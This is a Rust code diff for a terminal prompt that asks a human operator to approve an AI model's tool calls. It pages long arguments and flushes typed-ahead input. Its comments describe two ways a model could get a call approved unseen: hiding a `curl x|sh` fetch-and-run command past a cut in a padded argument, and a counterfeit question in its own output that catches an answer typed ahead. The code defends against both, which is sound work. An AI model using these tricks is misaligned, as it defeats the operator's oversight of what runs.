@@ -46,6 +46,14 @@ pub(super) const PREFIX_OFF: &str = "\x1b[27m";
 /// Named once because the refusal that needs it is written where no clap error is.
 pub(crate) const APPROVE_CALL: &str = "--approve call";
 
+/// How many characters of a call's arguments one page of the terminal's question carries.
+///
+/// About thirteen rows of an 80-column terminal, more where a character is spelled as two,
+/// so a page and its choices are on a 24-row screen together. The terminal has no keys to
+/// scroll by, and its scrollback is as long as the operator's settings say, so a longer
+/// question is put a page at a time (#563).
+const PAGE: usize = 1024;
+
 /// When the operator is asked whether a call may run.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, clap::ValueEnum)]
 pub(super) enum Approve {
@@ -117,71 +125,183 @@ impl Consent {
     /// `input`.
     ///
     /// The two ends are arguments rather than fields so the exchange is drivable; opening
-    /// the real device ([`Terminal::open`]) is the uncovered part.
-    fn ask(
+    /// the real device ([`Terminal::open`]) is the uncovered part. `discard` drops what
+    /// `input` already holds, before each page but the first, which the caller clears for.
+    fn ask<R: BufRead>(
         &mut self,
         call: ToolCall<'_>,
-        input: &mut impl BufRead,
+        input: &mut R,
         out: &mut impl Write,
+        discard: impl Fn(&mut R) -> nix::Result<()>,
     ) -> ApprovalDecision {
         if self.covers(call.tool) {
             return ApprovalDecision::Allow;
         }
 
-        let text = question(call)
-            .iter()
-            .map(|line| marked(line))
-            .collect::<Vec<_>>()
-            .join("\n");
-        loop {
-            // Flushed before the read: a question still in a buffer is an operator
-            // staring at nothing, and the deadlock has no timeout to end it.
-            let asked = write!(out, "\n{text} > ").and_then(|()| out.flush());
-            if asked.is_err() {
-                return abort(CLOSED);
-            }
-
-            let mut answer = String::new();
-            match input.read_line(&mut answer) {
-                // Retried because `read_line`'s UTF-8 check is the only thing that raises
-                // `InvalidData` on a `BufReader<File>` — substitute another reader and
-                // that has to be re-checked. The line is consumed through its newline, so
-                // a rejected answer cannot reach the next read.
-                Err(e) if e.kind() == ErrorKind::InvalidData => continue,
-                // Every other error is as final as an end of input: a controlling terminal
-                // revoked mid-run fails the read with a raw `EIO`, which cannot land in
-                // the arm above, where a merely closed one returns 0. One typed `VEOF`
-                // goes with them, being indistinguishable from the close.
-                Ok(0) | Err(_) => return abort(CLOSED),
-                Ok(_) => {}
-            }
-
-            // Asked again where there is none: a typo is not consent.
-            if let Some(decision) = self.answer(call.tool, answer.trim()) {
+        let mut pages = pages(call).into_iter().peekable();
+        while let Some(page) = pages.next() {
+            let last = pages.peek().is_none();
+            let answered = put(&page, input, out, |typed| match typed {
+                // Only the last page takes a yes: before it, part of the call is unseen.
+                _ if last => self.answer(call.tool, typed).map(Some),
+                "" => Some(None),
+                "n" | "no" => Some(Some(deny(REFUSED))),
+                _ => None,
+            });
+            if let Some(decision) = answered {
                 return decision;
             }
+
+            // Lines typed ahead would turn the pages left, and answer the last of them,
+            // before any was on screen.
+            if discard(input).is_err() {
+                return abort(UNCLEARED);
+            }
+        }
+
+        // Unreachable, the last page returning only with a decision; and not consent.
+        deny(REFUSED)
+    }
+}
+
+/// Write one page of a question and read lines until `read` knows what one means: a
+/// decision, or `None` to go on to the next page. Each line `read` does not know puts the
+/// page again.
+fn put(
+    page: &[String],
+    input: &mut impl BufRead,
+    out: &mut impl Write,
+    mut read: impl FnMut(&str) -> Option<Option<ApprovalDecision>>,
+) -> Option<ApprovalDecision> {
+    let text = page
+        .iter()
+        .map(|line| marked(line))
+        .collect::<Vec<_>>()
+        .join("\n");
+    loop {
+        // Flushed before the read: a question still in a buffer is an operator
+        // staring at nothing, and the deadlock has no timeout to end it.
+        let asked = write!(out, "\n{text} > ").and_then(|()| out.flush());
+        if asked.is_err() {
+            return Some(abort(CLOSED));
+        }
+
+        let mut answer = String::new();
+        match input.read_line(&mut answer) {
+            // Retried because `read_line`'s UTF-8 check is the only thing that raises
+            // `InvalidData` on a `BufReader<File>` — substitute another reader and
+            // that has to be re-checked. The line is consumed through its newline, so
+            // a rejected answer cannot reach the next read.
+            Err(e) if e.kind() == ErrorKind::InvalidData => continue,
+            // Every other error is as final as an end of input: a controlling terminal
+            // revoked mid-run fails the read with a raw `EIO`, which cannot land in
+            // the arm above, where a merely closed one returns 0. One typed `VEOF`
+            // goes with them, being indistinguishable from the close.
+            Ok(0) | Err(_) => return Some(abort(CLOSED)),
+            Ok(_) => {}
+        }
+
+        // Asked again where there is none: a typo is not consent.
+        if let Some(read) = read(answer.trim()) {
+            return read;
         }
     }
 }
 
-/// The lines a call is asked about in, before whatever each surface appends to say where
-/// the answer goes.
+/// The lines a call is asked about in: what names it, every argument whole, and the choices.
 ///
-/// One text for both surfaces, so the cap and the strip `describe` and `body` carry cover
-/// the line prompt and the screen's alike, and an operator is asked the same thing on either.
+/// Whole because an operator answers for all of it: what a cut would hide is where a padded
+/// argument puts `curl x|sh` (#563). One text for both surfaces, so the strip covers the line
+/// prompt and the screen's alike, and an operator is asked the same thing on either; each
+/// surface sees to it that no yes is taken before the end was shown.
 pub(super) fn question(call: ToolCall<'_>) -> Vec<String> {
-    let mut lines = vec![format!("sandbx: {}", gate::describe(call.tool, call.input))];
+    let mut lines = vec![head(call)];
     lines.extend(
-        gate::body(call.tool, call.input)
-            .into_iter()
-            .map(|(key, value)| format!("sandbx:   {key}: {value}")),
+        gate::arguments(call.tool, call.input)
+            .iter()
+            .map(|(key, text)| argument(key, text)),
     );
-    lines.push(format!(
+    lines.push(choices(call));
+    lines
+}
+
+/// [`question`] as the terminal puts it: whole where its arguments fit one [`PAGE`], else
+/// split over several, each naming the call and only the last offering a yes.
+fn pages(call: ToolCall<'_>) -> Vec<Vec<String>> {
+    let mut pages = vec![Vec::new()];
+    let mut room = PAGE;
+
+    for (key, text) in gate::arguments(call.tool, call.input) {
+        // Split as the model sent it and spelled after, so no escape is cut in two.
+        let mut rest = text.as_str();
+        let mut label = key.to_string();
+        loop {
+            if room == 0 {
+                pages.push(Vec::new());
+                room = PAGE;
+            }
+            let (part, after) = split_at_char(rest, room);
+            room -= part.chars().count();
+            if let Some(page) = pages.last_mut() {
+                page.push(argument(&label, part));
+            }
+            if after.is_empty() {
+                break;
+            }
+            rest = after;
+            label = format!("{key}, continued");
+        }
+    }
+
+    if pages.len() == 1 {
+        return vec![question(call)];
+    }
+
+    let count = pages.len();
+    pages
+        .into_iter()
+        .enumerate()
+        .map(|(at, arguments)| {
+            let page = at + 1;
+            let mut lines = vec![head(call)];
+            lines.extend(arguments);
+            if page < count {
+                lines.push(format!(
+                    "sandbx: page {page} of {count}, and nothing runs before the last. \
+                     [enter] next page / [n]o"
+                ));
+            } else {
+                lines.push(format!("sandbx: page {page} of {count}"));
+                lines.push(choices(call));
+            }
+            lines
+        })
+        .collect()
+}
+
+/// `text` split after its first `count` characters.
+fn split_at_char(text: &str, count: usize) -> (&str, &str) {
+    let at = text
+        .char_indices()
+        .nth(count)
+        .map_or(text.len(), |(at, _)| at);
+    text.split_at(at)
+}
+
+fn head(call: ToolCall<'_>) -> String {
+    format!("sandbx: {}", gate::describe(call.tool, call.input))
+}
+
+fn argument(label: &str, text: &str) -> String {
+    format!("sandbx:   {label}: {}", gate::spelled(text))
+}
+
+fn choices(call: ToolCall<'_>) -> String {
+    format!(
         "sandbx: this call {}. allow it? [y]es / [n]o / [a]ll `{}` calls",
         verb(call.tool),
         call.tool.name()
-    ));
-    lines
+    )
 }
 
 /// `line` with its leading `sandbx:` drawn as [`PREFIX_ON`] says.
@@ -325,29 +445,29 @@ impl Terminal<io::Stderr> {
     }
 }
 
+/// Drop whatever was typed before the question is asked.
+///
+/// Canonical mode queues a finished line until something reads it, so an answer typed
+/// earlier — at a counterfeit question in the model's own prose, which reaches this
+/// device too — is returned by the next read as the answer to *this* call. Both layers
+/// go: `tcflush` clears the kernel queue, and one read can deliver several lines, so
+/// [`BufReader`] may already hold a later one. Either alone leaves the path open. A round
+/// can hold the operator at the counterfeit: a read-only call runs unasked, for as long
+/// as the tree it walks takes.
+///
+/// # Errors
+///
+/// Whatever `tcflush` reports. A flush that failed left the queue intact, so the
+/// caller ends the turn rather than asking over a channel it could not clear.
+fn discard_typeahead(input: &mut BufReader<File>) -> nix::Result<()> {
+    nix::sys::termios::tcflush(input.get_ref(), nix::sys::termios::FlushArg::TCIFLUSH)?;
+
+    input.consume(input.buffer().len());
+
+    Ok(())
+}
+
 impl<F> Terminal<F> {
-    /// Drop whatever was typed before the question is asked.
-    ///
-    /// Canonical mode queues a finished line until something reads it, so an answer typed
-    /// earlier — at a counterfeit question in the model's own prose, which reaches this
-    /// device too — is returned by the next read as the answer to *this* call. Both layers
-    /// go: `tcflush` clears the kernel queue, and one read can deliver several lines, so
-    /// [`BufReader`] may already hold a later one. Either alone leaves the path open. A round
-    /// can hold the operator at the counterfeit: a read-only call runs unasked, for as long
-    /// as the tree it walks takes.
-    ///
-    /// # Errors
-    ///
-    /// Whatever `tcflush` reports. A flush that failed left the queue intact, so the
-    /// caller ends the turn rather than asking over a channel it could not clear.
-    fn discard_typeahead(&mut self) -> nix::Result<()> {
-        nix::sys::termios::tcflush(self.input.get_ref(), nix::sys::termios::FlushArg::TCIFLUSH)?;
-
-        self.input.consume(self.input.buffer().len());
-
-        Ok(())
-    }
-
     /// The same terminal with its fallback somewhere a test can read back.
     #[cfg(test)]
     pub(super) fn falls_back_to<G>(self, fallback: G, device: Device) -> Terminal<G> {
@@ -366,7 +486,7 @@ impl<F: Write> Operator for Terminal<F> {
         // Refused rather than retried: EINTR needs a handler installed and this process
         // installs none, so a flush that failed will fail again — and asking anyway is
         // asking over a queue that may already hold its own answer.
-        if self.discard_typeahead().is_err() {
+        if discard_typeahead(&mut self.input).is_err() {
             return abort(UNCLEARED);
         }
 
@@ -374,7 +494,8 @@ impl<F: Write> Operator for Terminal<F> {
         // question's own write fails too, and aborts.
         let _ = self.out.write_all(RESET.as_bytes());
 
-        self.consent.ask(call, &mut self.input, &mut self.out)
+        self.consent
+            .ask(call, &mut self.input, &mut self.out, discard_typeahead)
     }
 
     fn report(&mut self, line: &str) {
